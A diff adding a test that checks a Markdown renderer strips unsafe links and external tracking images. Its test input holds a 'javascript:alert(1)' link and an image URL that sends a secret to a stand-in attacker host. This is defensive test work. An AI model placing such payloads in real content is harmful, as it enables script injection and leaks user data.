@@ -207,6 +207,21 @@ describe('Shared UI primitives', () => {
     expect(pre).toHaveTextContent('x = 1');
   });
 
+  it('MarkdownContent blocks unsafe link schemes and external tracking images by default', () => {
+    const { container } = renderWithI18n(
+      <MarkdownContent
+        content={
+          '[Click evil](javascript:alert(1)) and [Safe](https://docs.python.org/3/) and ![Leak](https://attacker.example/steal?secret=1)'
+        }
+      />,
+    );
+    const links = Array.from(container.querySelectorAll('a'));
+    expect(links).toHaveLength(1);
+    expect(links[0]).toHaveAttribute('href', 'https://docs.python.org/3/');
+    expect(container.textContent).toContain('Click evil');
+    expect(container.querySelector('img')).toBeNull();
+  });
+
   it('ToastProvider decrements rate-limit countdown and clears when finished', () => {
     vi.useFakeTimers();
     try {
